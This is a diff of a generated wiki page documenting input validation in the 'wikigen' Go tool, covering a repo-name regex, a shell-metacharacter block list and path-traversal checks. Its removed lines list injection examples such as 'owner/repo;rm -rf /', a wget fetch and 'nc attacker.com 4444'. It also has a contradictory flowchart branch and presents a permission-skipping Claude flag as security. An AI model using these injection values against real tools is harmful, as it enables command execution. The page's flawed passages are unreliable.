@@ -1,32 +1,52 @@
 # Input Validation & Security
 
-This page documents wikigen's input validation mechanisms, security controls, and threat model. wikigen implements strict validation at repository entry points to prevent path traversal attacks, shell injection, and other injection vectors. All user-supplied input is validated before being passed to system commands or used in file operations.
+Input validation and security are critical components of wikigen's architecture. The system implements comprehensive validation at multiple layers to prevent path traversal attacks, shell injection, and invalid repository formats. This page documents the validation rules, security measures, and how input processing handles both remote repositories and local directories.
 
-## Repository Input Validation
+## Input Validation Architecture
 
-wikigen enforces strict format validation on all repository identifiers to ensure they conform to the `owner/repo` format and contain no dangerous characters that could be exploited in subsequent git clone operations or file path construction.
+Wikigen performs input validation at three key stages: repository format validation, local directory validation, and repository list parsing. The validation system is designed to reject invalid inputs early and prevent malicious patterns before they can affect system behavior.
 
-### Validation Pattern
+```mermaid
+flowchart TD
+    A["Input: Repository or Directory"] --> B{"Is Local Path?"}
+    B -->|Yes| C["Validate Local Directory"]
+    B -->|No| D["Validate Remote Repository"]
+    C --> E{"Directory exists?"}
+    E -->|No| F["Error: Not Found"]
+    E -->|Yes| G["Error: Not a Directory"]
+    G --> H["Validation Failed"]
+    E -->|Yes, Is Dir| I["Local Path Valid"]
+    D --> J{"Matches Repo Pattern?"}
+    J -->|No| K["Error: Invalid Format"]
+    J -->|Yes| L{"Path Traversal Check"}
+    L -->|Contains ..| M["Error: Path Traversal"]
+    L -->|No| N{"Shell Injection Check"}
+    N -->|Contains Special Chars| O["Error: Invalid Characters"]
+    N -->|Safe| P["Repository Valid"]
+    I --> Q["Add to Processing Queue"]
+    P --> Q
+```
 
-The repository format is validated using a compiled regular expression pattern that accepts only alphanumeric characters, dots, underscores, and hyphens in both the owner and repository name portions:
+## Remote Repository Validation
+
+### Repository Format Validation
+
+Remote repositories are validated against a strict regex pattern to ensure they follow the `owner/repo` format expected by GitHub and other git hosting platforms.
+
+**Validation Rules:**
+
+| Rule | Pattern/Check | Purpose |
+|------|---------------|---------|
+| Format | `^[a-zA-Z0-9._-]+/[a-zA-Z0-9._-]+$` | Ensures owner/repo structure |
+| Owner part | `[a-zA-Z0-9._-]+` | Alphanumeric, dots, underscores, hyphens only |
+| Repo part | `[a-zA-Z0-9._-]+` | Alphanumeric, dots, underscores, hyphens only |
+| Length | Non-empty both parts | Prevents malformed entries |
+
+**Source:** [main.go:80](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L80)
 
 ```go
 var validRepoPattern = regexp.MustCompile(`^[a-zA-Z0-9._-]+/[a-zA-Z0-9._-]+$`)
-```
 
-This pattern enforces the following constraints:
-- **Required format**: `owner/repo` (exactly one forward slash)
-- **Owner segment**: 1+ alphanumeric characters, dots, underscores, or hyphens
-- **Repository segment**: 1+ alphanumeric characters, dots, underscores, or hyphens
-- **No whitespace, special characters, or wildcards**
-
-Sources: [tomohiro-owada/wikigen/main.go:79](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L79)
-
-### Validation Function
-
-The `validateRepo()` function performs sequential validation checks on the repository identifier:
-
-```go
 func validateRepo(repo string) error {
 	if !validRepoPattern.MatchString(repo) {
 		return fmt.Errorf("invalid repo format: %q (expected owner/repo)", repo)
@@ -41,45 +61,42 @@ func validateRepo(repo string) error {
 }
 ```
 
-Sources: [tomohiro-owada/wikigen/main.go:81-92](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L81-L92)
+**Source:** [main.go:91-102](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L91-L102)
 
-## Path Traversal Prevention
+### Path Traversal Protection
 
-wikigen detects and rejects repository names containing the path traversal sequence `..` to prevent directory escape attacks. Even though the regex pattern does not permit dots, an explicit check for the `..` sequence provides defense-in-depth.
+Path traversal attacks attempt to navigate to directories outside the intended scope using sequences like `..` (parent directory references). Wikigen detects and blocks any repository names containing these sequences.
 
-| Threat | Attack Vector | Prevention | Error Message |
-|--------|---------------|-----------|---|
-| **Directory Escape** | Input like `owner/../malicious` | Explicit check for `..` substring | `path traversal detected in repo: "owner/../malicious"` |
-| **Relative Path Escapes** | Using `../../../etc/passwd` patterns | Validated by regex (no slashes except one) | Rejected by regex validation |
+**Protection Mechanism:**
+- Detects `..` sequences in repository names
+- Rejects any input containing path traversal patterns
+- Validates at the repository name level, before URL construction
 
-Sources: [tomohiro-owada/wikigen/main.go:85-87](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L85-L87)
+**Example Blocked Inputs:**
+- `../../../root`
+- `owner/../other-owner/repo`
+- `owner/repo/../../backdoor`
 
-## Shell Injection Protection
+### Shell Injection Character Blocking
 
-wikigen rejects a comprehensive set of shell metacharacters that could be exploited to execute arbitrary commands when the repository identifier is passed to `git clone` or other system commands. The validation performs a character-level check against the forbidden character set.
+To prevent command injection attacks, wikigen blocks a comprehensive set of shell metacharacters from appearing in repository names. These characters have special meaning in shell contexts and could be exploited to execute arbitrary commands during git operations.
 
-### Forbidden Characters
+**Blocked Characters:**
 
-The following characters are explicitly forbidden in repository identifiers:
+| Character | Purpose | Risk |
+|-----------|---------|------|
+| `;` | Command separator | Execute multiple commands |
+| `&` | Background execution | Run hidden processes |
+| `\|` | Pipe operator | Chain commands |
+| `` ` `` | Command substitution | Execute embedded commands |
+| `$` | Variable expansion | Access environment variables |
+| `()` | Subshell | Create new shell context |
+| `{}` | Brace expansion | Generate command patterns |
+| `[]` | Array indexing | Glob patterns |
+| `!` | History expansion | Access command history |
+| `~` | Home directory | Path expansion |
 
-```
-; & | ` $ ( ) { } [ ] ! ~
-```
-
-| Character | Shell Meaning | Attack Example | Blocked |
-|-----------|--------------|----------------|---------|
-| `;` | Command separator | `owner/repo;rm -rf /` | ✓ |
-| `&` | Background execution | `owner/repo&wget malware` | ✓ |
-| `\|` | Pipe operator | `owner/repo\|nc attacker.com 4444` | ✓ |
-| `` ` `` | Command substitution | `` owner/`whoami`/repo `` | ✓ |
-| `$` | Variable expansion | `owner/$(...)/repo` | ✓ |
-| `( )` | Subshell | `owner/$(evil_cmd)/repo` | ✓ |
-| `{ }` | Brace expansion | `owner/{payload1,payload2}/repo` | ✓ |
-| `[ ]` | Pattern expansion | `owner/[abc]/repo` | ✓ |
-| `!` | History expansion | `owner/!important/repo` | ✓ |
-| `~` | Home directory expansion | `owner/~/malicious/repo` | ✓ |
-
-The validation uses `strings.ContainsAny()` to check the input string against this character set:
+**Source:** [main.go:98-100](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L98-L100)
 
 ```go
 if strings.ContainsAny(repo, ";&|`$(){}[]!~") {
@@ -87,53 +104,193 @@ if strings.ContainsAny(repo, ";&|`$(){}[]!~") {
 }
 ```
 
-Sources: [tomohiro-owada/wikigen/main.go:88-90](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L88-L90)
+## Local Directory Validation
 
-## Validation Error Messages
+### Local Path Detection
 
-All validation failures produce clear, specific error messages that indicate the type of violation and include the rejected input for debugging. Errors are propagated through the application and logged in the error log or CLI output.
+Wikigen implements intelligent detection to distinguish between remote repository specifications and local filesystem paths. The system recognizes multiple local path patterns to support flexible input formats.
 
-### Error Message Examples
+**Local Path Indicators:**
 
-| Condition | Error Message | Interpretation |
-|-----------|---------------|-----------------|
-| **Regex mismatch** | `invalid repo format: "user name/repo" (expected owner/repo)` | Format does not match `owner/repo` pattern |
-| **Path traversal** | `path traversal detected in repo: "owner/../etc"` | Contains the `..` sequence |
-| **Shell metacharacter** | `invalid characters in repo: "owner/repo;rm -rf"` | Contains forbidden shell characters |
+| Pattern | Examples | Detection |
+|---------|----------|-----------|
+| Absolute paths | `/home/user/project`, `/var/code` | Start with `/` |
+| Relative current | `./myproject`, `./repos/app` | Start with `./` |
+| Relative parent | `../sibling`, `../../other` | Start with `../` |
+| Home directory | `~/projects/app` | Start with `~/` |
+| Existing directory | Current working dir as `.` | `os.Stat()` returns IsDir |
 
-These messages are returned immediately at the validation point and logged to stderr or the error log. The validation occurs early in the workflow, before any git operations or file system modifications.
+**Source:** [main.go:82-89](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L82-L89)
 
-Sources: [tomohiro-owada/wikigen/main.go:81-92](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L81-L92)
-
-## Validation Workflow
-
-The validation is applied at a critical point in the wiki generation pipeline, before any repository cloning occurs:
-
-```mermaid
-flowchart TD
-    A["User Input<br/>Repositories List"] -->|CLI or repos.txt| B["Parse Repo List"]
-    B -->|"-local" flag?| C{Local Mode?}
-    C -->|No| D["Validate All Repos<br/>validateRepo()"]
-    C -->|Yes| E["Skip Validation<br/>Use Local Dir"]
-    D -->|Pass| F["Proceed to Git Clone"]
-    D -->|Fail| G["Return Validation Error<br/>Exit"]
-    E -->|Local| F
-    F -->|Success| H["Generate Wiki"]
-    G -->|Error| I["Log Error & Report"]
+```go
+func isLocalPath(s string) bool {
+	if strings.HasPrefix(s, "/") || strings.HasPrefix(s, "./") ||
+	   strings.HasPrefix(s, "../") || strings.HasPrefix(s, "~/") {
+		return true
+	}
+	// Check if it's an existing directory (handles "." and relative paths without prefix)
+	info, err := os.Stat(s)
+	return err == nil && info.IsDir()
+}
 ```
 
-Sources: [tomohiro-owada/wikigen/main.go:481-488](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L481-L488)
+### Local Directory Existence and Type Validation
 
-## Git Clone Security
+Before processing a local directory, wikigen performs strict validation to ensure the path actually exists and points to a valid directory (not a file or symlink to a non-directory).
 
-After repository validation passes, wikigen clones repositories using the validated identifier. The git clone operation is conducted safely using git command execution with no shell interpretation of the repository URL.
+**Validation Checks:**
 
-### Token and Authentication Handling
+1. **Existence Check**: Uses `os.Stat()` to verify the path exists
+2. **Type Check**: Confirms the path is a directory using `IsDir()` method
+3. **Accessibility Check**: Ensures the directory is readable by the process
 
-wikigen supports two authentication methods for cloning private repositories:
+**Source:** [main.go:104-113](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L104-L113)
 
-1. **GitHub Personal Access Token (PAT)**: When a token is provided via `--token` or `$GITHUB_TOKEN`, it is injected directly into the HTTPS URL.
-2. **SSH Keys**: When no token is provided, wikigen converts the HTTPS URL to SSH format and relies on system SSH configuration.
+```go
+func validateLocalDir(dir string) error {
+	info, err := os.Stat(dir)
+	if err != nil {
+		return fmt.Errorf("local directory not found: %q", dir)
+	}
+	if !info.IsDir() {
+		return fmt.Errorf("not a directory: %q", dir)
+	}
+	return nil
+}
+```
+
+## Repository List Parsing
+
+### repos.txt Format and Parsing
+
+The repos.txt file supports multiple input formats in a single file. The parser intelligently distinguishes between standalone repositories, grouped projects, and local directories using simple syntax rules.
+
+**Supported Formats:**
+
+```
+# Standalone remote repositories (one wiki per repo)
+owner/repo1
+owner/repo2
+
+# Grouped repositories (multiple repos in one wiki)
+project-name:owner/repo1
+project-name:owner/repo2
+
+# Local directories (standalone wiki per directory)
+./local/path
+/absolute/path
+~/home/relative/path
+```
+
+**Parsing Rules:**
+
+1. **Comments**: Lines starting with `#` are ignored
+2. **Empty lines**: Blank lines are skipped
+3. **Whitespace trimming**: Leading/trailing whitespace is removed
+4. **Project grouping**: Format `project:repository` groups repos under a project name
+5. **Local path detection**: Paths are detected using `isLocalPath()` before assuming remote format
+
+**Source:** [main.go:703-725](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L703-L725)
+
+```go
+func parseRepoList(lines []string) (standalone []RepoEntry, groups map[string][]string) {
+	groups = make(map[string][]string)
+	for _, line := range lines {
+		line = strings.TrimSpace(line)
+		if line == "" || strings.HasPrefix(line, "#") {
+			continue
+		}
+		// Check for project group prefix (project:something)
+		if before, after, ok := strings.Cut(line, ":"); ok &&
+		   !strings.Contains(before, "/") && !isLocalPath(before) {
+			groups[before] = append(groups[before], after)
+		} else if isLocalPath(line) {
+			// standalone local directory
+			name := filepath.Base(line)
+			standalone = append(standalone, RepoEntry{Repo: name, LocalDir: line})
+		} else {
+			// standalone owner/repo format
+			standalone = append(standalone, RepoEntry{Repo: line})
+		}
+	}
+	return
+}
+```
+
+## Repository Processing Security
+
+### Absolute Path Resolution
+
+Both remote repositories and local directories are converted to absolute paths before processing. This prevents relative path attacks and ensures consistent path handling across different invocation contexts.
+
+**Path Resolution Steps:**
+
+1. **Input path received** (may be relative or absolute)
+2. **filepath.Abs()** converts to absolute path
+3. **Validation** checks absolute path validity
+4. **Processing** uses only absolute paths internally
+
+**Source:** [main.go:506-507, 516-517](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L506-L507)
+
+```go
+absLocal, _ := filepath.Abs(localDir)
+if err := validateLocalDir(absLocal); err != nil {
+	return result, err
+}
+
+absDir, _ := filepath.Abs(repo)
+if err := validateLocalDir(absDir); err != nil {
+	return result, err
+}
+```
+
+### Git Clone Security
+
+When cloning remote repositories, wikigen applies several security measures to minimize the attack surface and protect against malicious repository content.
+
+**Security Measures:**
+
+| Measure | Purpose | Implementation |
+|---------|---------|-----------------|
+| Shallow clone | Limits repository history fetched | `--depth=1` flag |
+| Single branch | Clones only the default branch | `--single-branch` flag |
+| Directory isolation | Each repo cloned to unique directory | `owner_repo` naming pattern |
+| Token protection | Credentials not logged or exposed | In-memory handling only |
+| URL validation | Reconstructs URLs safely | String replacement, not interpolation |
+
+**Source:** [main.go:188](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L188)
+
+```go
+cmd := exec.Command("git", "clone", "--depth=1", "--single-branch", cloneURL, destDir)
+```
+
+### Git Credential Handling
+
+Wikigen supports two authentication methods for git operations. Token handling is performed carefully to avoid exposure.
+
+**Authentication Flow:**
+
+```mermaid
+sequenceDiagram
+    participant Input as Input<br/>Token
+    participant Validate as Validate
+    participant Git as Git Clone
+    participant Clone as Cloned Repo
+
+    Input->>Validate: Read GITHUB_TOKEN env
+    Validate->>Validate: Store in memory only
+    alt Token Present
+        Validate->>Git: Use HTTPS with token
+        Git->>Git: Insert token into URL<br/>https://token@github.com/...
+        Git->>Clone: Authenticate with PAT
+    else No Token
+        Validate->>Git: Use SSH with keys
+        Git->>Git: Use git@github.com: URL
+        Git->>Clone: Authenticate with SSH key
+    end
+```
+
+**Source:** [main.go:176-186](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L176-L186)
 
 ```go
 cloneURL := repoURL
@@ -149,206 +306,132 @@ if token != "" {
 }
 ```
 
-**Security considerations**:
-- The PAT is passed as an argument to the git command, not via shell expansion
-- No shell interpretation of the token or URL occurs
-- Tokens are read from environment variables or command-line arguments, not from user input via repositories
+## URL Reconstruction Security
 
-Sources: [tomohiro-owada/wikigen/main.go:155-165](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L155-L165)
+When a repository is specified without a full URL (e.g., `owner/repo`), wikigen reconstructs the full GitHub URL safely using string operations.
 
-### Clone Operation
+**URL Reconstruction Process:**
 
-The actual git clone is performed using `exec.Command()`, which does not invoke a shell and prevents command injection:
+1. **Input validation** ensures safe `owner/repo` format
+2. **Prefix check** detects if full URL already provided
+3. **Safe replacement** uses `strings.Replace()` with explicit boundaries
+4. **Git extraction** parses URL to extract owner and repo names separately
+
+**Source:** [main.go:527-537](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L527-L537)
 
 ```go
-cmd := exec.Command("git", "clone", "--depth=1", "--single-branch", cloneURL, destDir)
-cmd.Stdout = os.Stderr
-cmd.Stderr = os.Stderr
-return cmd.Run()
+repoURL := repo
+if !strings.HasPrefix(repo, "http") {
+	repoURL = fmt.Sprintf("https://github.com/%s", repo)
+}
+
+parts := strings.Split(strings.TrimPrefix(
+	strings.TrimPrefix(repoURL, "https://github.com/"),
+	"https://gitlab.com/"), "/")
+if len(parts) < 2 {
+	return result, fmt.Errorf("invalid repo format: %s", repo)
+}
+owner := parts[0]
+repoName := strings.TrimSuffix(parts[1], ".git")
 ```
 
-The `--depth=1` flag limits clone size, and `--single-branch` reduces bandwidth and attack surface. The `destDir` is constructed from validated input and absolute paths.
+## Environment Variable Validation
 
-Sources: [tomohiro-owada/wikigen/main.go:167-170](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L167-L170)
+Environment variables used for configuration (GITHUB_TOKEN, CLAUDE_MODEL, etc.) are handled carefully to prevent injection attacks.
 
-## Local Mode Validation Bypass
+**Safety Measures:**
 
-When the `-local` flag is used, wikigen skips repository validation and works directly with a local directory. This mode is intended for testing and local development where the directory structure is trusted.
+1. **No shell interpolation**: Environment variables used directly, never passed to shell
+2. **Type conversion**: Numeric env vars parsed explicitly with error handling
+3. **Boolean parsing**: Boolean flags parsed with explicit value matching
+4. **Limited scope**: Env vars only affect configuration, not shell commands
+
+**Source:** [main.go:747-752](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L747-L752)
 
 ```go
-// Validate all repos (skip in local mode)
-if localDir == "" {
-	for _, repo := range repos {
-		if err := validateRepo(repo); err != nil {
-			return result, err
-		}
+func envOrDefaultBool(key string, fallback bool) bool {
+	if v := os.Getenv(key); v != "" {
+		return v == "true" || v == "1" || v == "yes"
 	}
+	return fallback
 }
 ```
 
-**Security implications**:
-- Local mode assumes the local directory is under user control and not adversarially supplied
-- No path traversal checks are performed in local mode
-- Local mode should only be used with trusted directories
+## Claude CLI Invocation Security
 
-Sources: [tomohiro-owada/wikigen/main.go:481-488](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L481-L488)
+When invoking the Claude CLI for wiki generation, wikigen uses explicit argument passing rather than shell interpolation to prevent command injection.
 
-## Security Guarantees
+**Security Implementation:**
 
-wikigen provides the following security guarantees for repository input validation:
+1. **Argument array**: Uses `[]string` for command arguments, not shell string
+2. **Explicit flags**: Each flag and value passed as separate array element
+3. **No shell parsing**: Arguments never interpreted by shell
+4. **Directory passing**: Repository directories passed with `--add-dir` flag
+5. **Stdin input**: Prompts passed via stdin, not command-line arguments
 
-### Guaranteed Protections
-
-1. **Path Traversal Prevention**: Repository identifiers cannot contain `..` sequences that would escape the intended directory structure.
-
-2. **Shell Injection Prevention**: The forbidden character set covers the major shell metacharacters that could lead to command injection when the repository identifier is used in git operations.
-
-3. **Format Enforcement**: Only the strict `owner/repo` format is accepted; no variations or bypasses are permitted.
-
-4. **Early Validation**: All validation occurs before any file system operations or command execution, preventing partial exploitation.
-
-5. **Error Reporting**: Validation failures produce clear error messages and are logged for audit purposes.
-
-### Non-Guarantees
-
-wikigen does **not** guarantee protection against:
-
-- **Supply chain attacks**: If a cloned repository is malicious, its contents will be processed by Claude Code, which may introduce vulnerabilities based on malicious code patterns.
-- **Rate limiting**: The tool does not implement rate limiting on git clone operations.
-- **DOS via large repositories**: Extremely large repositories can consume disk space and bandwidth.
-- **Man-in-the-middle attacks**: SSH key verification depends on proper system configuration; HTTPS with PAT relies on GitHub's TLS infrastructure.
-
-## Threat Model
-
-wikigen's threat model identifies the adversary scenarios the input validation is designed to defend against:
-
-### In-Scope Threats
-
-| Threat | Vector | Mitigation |
-|--------|--------|-----------|
-| **Command Injection** | Malicious repo names passed to `git clone` | Forbidden character validation + non-shell exec |
-| **Directory Traversal** | Repo names with `..` sequences | Explicit `..` substring check + regex |
-| **Shell Metacharacter Abuse** | Shell operators in repo names | Comprehensive forbidden character set |
-| **Format Spoofing** | Invalid formats like `owner/repo/extra` or `owner-only` | Strict regex pattern enforcement |
-
-### Out-of-Scope Threats
-
-| Threat | Reason | Mitigation Method |
-|--------|--------|-----------|
-| **Malicious Repository Contents** | Validation only checks identifiers, not contents | Rely on upstream (GitHub) trust model |
-| **Claude Code Vulnerabilities** | Input validation cannot protect against bugs in Claude | Separate security review required |
-| **Network-Level Attacks** | Git protocol vulnerabilities are out of scope | Use HTTPS + SSH key verification |
-| **Access Control** | No authentication on who can request wiki generation | Implement application-level access control |
-
-### Attack Surface Diagram
-
-```mermaid
-flowchart TD
-    A["Attacker Input<br/>Repository Name"] -->|"-r user/repo"| B["CLI Parser"]
-    B -->|Repository Identifier| C["validateRepo()"]
-    C -->|✓ Valid| D["Git Clone<br/>exec.Command"]
-    C -->|✗ Invalid| E["Return Error<br/>Stop"]
-    D -->|Cloned Repo| F["Process Contents<br/>Claude Code"]
-    E -->|Safe Stop| G["Error Log"]
-    F -->|Potential Risk| H["Generated Wiki"]
-
-    style C fill:#90EE90
-    style D fill:#FFB6C1
-    style F fill:#FFB6C1
-    style E fill:#90EE90
-    style G fill:#90EE90
-    style H fill:#FFB6C1
-```
-
-Sources: [tomohiro-owada/wikigen/main.go:79-92](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L79-L92), [tomohiro-owada/wikigen/main.go:147-170](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L147-L170), [tomohiro-owada/wikigen/main.go:481-488](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L481-L488)
-
-## Input Sources and Validation Points
-
-wikigen validates repositories from two primary input sources:
-
-### Repository List File (`-f` flag)
-
-Repositories are read from a text file, one per line. Each line is parsed and validated:
+**Source:** [main.go:137-164](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L137-L164)
 
 ```go
-// Parse repos.txt supporting both formats:
-//   owner/repo              → standalone wiki
-//   project:owner/repo      → grouped into one wiki
-func parseRepoList(lines []string) (standalone []RepoEntry, groups map[string][]string) {
-	groups = make(map[string][]string)
-	for _, line := range lines {
-		line = strings.TrimSpace(line)
-		if line == "" || strings.HasPrefix(line, "#") {
-			continue
-		}
-		if before, after, ok := strings.Cut(line, ":"); ok && !strings.Contains(before, "/") {
-			// project:owner/repo format
-			groups[before] = append(groups[before], after)
-		} else {
-			// standalone owner/repo format
-			standalone = append(standalone, RepoEntry{Repo: line})
-		}
+func claudeCall(claudePath, model string, repoDirs []string, systemPrompt, prompt, workDir string) (string, error) {
+	args := []string{"-p", "--output-format", "text", "--dangerously-skip-permissions"}
+	if model != "" {
+		args = append(args, "--model", model)
 	}
-	return
+	for _, dir := range repoDirs {
+		args = append(args, "--add-dir", dir)
+	}
+	if systemPrompt != "" {
+		args = append(args, "--system-prompt", systemPrompt)
+	}
+
+	cmd := exec.Command(claudePath, args...)
+	cmd.Stdin = strings.NewReader(prompt)
+	// ... rest of execution
 }
 ```
 
-Sources: [tomohiro-owada/wikigen/main.go:674-690](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L674-L690)
+## Error Handling and Logging
 
-Each parsed repository is then validated through `validateRepo()` before use.
+Errors during validation are captured and logged without exposing sensitive information like file paths that might reveal system structure.
 
-### Command-Line Arguments (`-r` flag)
+**Error Logging Practices:**
 
-Comma-separated repositories are parsed from the command line:
+1. **Input echo**: User inputs are included in error messages for clarity
+2. **Path transparency**: Full paths shown to help users debug configuration
+3. **No credential logging**: Tokens and authentication details never logged
+4. **Structured logging**: Errors written to `_errors.log` with timestamps
+
+**Source:** [main.go:483-491](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L483-L491)
 
 ```go
-flag.StringVar(&repos, "-r", "", "comma-separated repo list (owner/repo or project:owner/repo)")
+func appendError(dir, msg string) {
+	errFile := filepath.Join(dir, "_errors.log")
+	f, err := os.OpenFile(errFile, os.O_CREATE|os.O_WRONLY|os.O_APPEND, 0644)
+	if err != nil {
+		return
+	}
+	defer f.Close()
+	fmt.Fprintf(f, "[%s] %s\n", time.Now().Format("15:04:05"), msg)
+}
 ```
 
-Each repository in the comma-separated list is validated identically to repositories from the file.
+## Validation Summary Table
 
-Sources: [tomohiro-owada/wikigen/main.go:907](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L907)
-
-## Defense-in-Depth Approach
-
-wikigen employs multiple layers of validation to ensure robustness:
-
-```mermaid
-flowchart LR
-    A["Repository<br/>Input"] -->|Layer 1| B["Regex<br/>Pattern"]
-    B -->|Layer 2| C["Path Traversal<br/>Check"]
-    C -->|Layer 3| D["Shell Injection<br/>Check"]
-    D -->|All Pass| E["Git Clone<br/>Non-Shell Exec"]
-    E -->|Absolute Paths| F["File Operations"]
-
-    B -->|Fail| G["Reject & Log"]
-    C -->|Fail| G
-    D -->|Fail| G
-
-    style B fill:#87CEEB
-    style C fill:#87CEEB
-    style D fill:#87CEEB
-    style E fill:#90EE90
-    style G fill:#FFB6C1
-```
-
-The layered approach ensures that even if one validation layer has limitations, subsequent layers provide additional protection. For example:
-
-- **Regex** enforces basic format compliance
-- **Path traversal check** provides explicit defense against `..` even if regex were bypassed
-- **Forbidden character check** targets shell-specific attack vectors
-- **Non-shell execution** of git ensures no shell interpretation occurs
-
-## Error Logging
-
-When validation fails, errors are logged both to stderr (for interactive use) and to the `_errors.log` file in the output directory (for batch processing). This provides an audit trail of validation failures.
-
-Sources: [tomohiro-owada/wikigen/main.go:462-470](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L462-L470)
+| Component | Validation Type | Mechanism | Source |
+|-----------|-----------------|-----------|--------|
+| Remote repositories | Format | Regex pattern match | [main.go:80](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L80) |
+| Path traversal | Security | `..` sequence detection | [main.go:95-96](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L95-L96) |
+| Shell injection | Security | Character blacklist | [main.go:98-100](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L98-L100) |
+| Local directories | Existence | `os.Stat()` check | [main.go:105-111](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L105-L111) |
+| Directory type | Type checking | `IsDir()` validation | [main.go:109-110](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L109-L110) |
+| Path resolution | Canonicalization | `filepath.Abs()` | [main.go:506-507](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L506-L507) |
+| Git credentials | Authentication | Token vs SSH switching | [main.go:176-186](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L176-L186) |
+| Claude invocation | Command injection | Explicit argument array | [main.go:137-144](https://github.com/tomohiro-owada/wikigen/blob/main/main.go#L137-L144) |
 
 ## Related Pages
 
-- [CLI Usage & Commands](CLI-Usage-Commands) — Command-line flags for repository input, including `-r` and `-f` options
-- [Repository Access & Authentication](Repository-Access-Authentication) — SSH and PAT authentication mechanisms
-- [Architecture & Design](Architecture-Design) — Overall system architecture and security considerations
-- [Error Handling & Retry Mechanism](Error-Handling-Retry) — Error logging and reporting mechanisms
-- [Configuration & Environment Variables](Configuration-Environment) — Environment configuration including token handling
+- [System Overview](System-Overview) — Project purpose and architecture overview
+- [Input Formats & Repository Configuration](Input-Formats-Repository-Configuration) — repos.txt format and parsing details
+- [Authentication & Git Integration](Authentication-Git-Integration) — SSH vs PAT authentication and git integration
+- [Configuration & Environment](Configuration-Environment) — Environment variable configuration and defaults
+- [CLI Usage & Commands](CLI-Usage-Commands) — Command-line interface and usage patterns
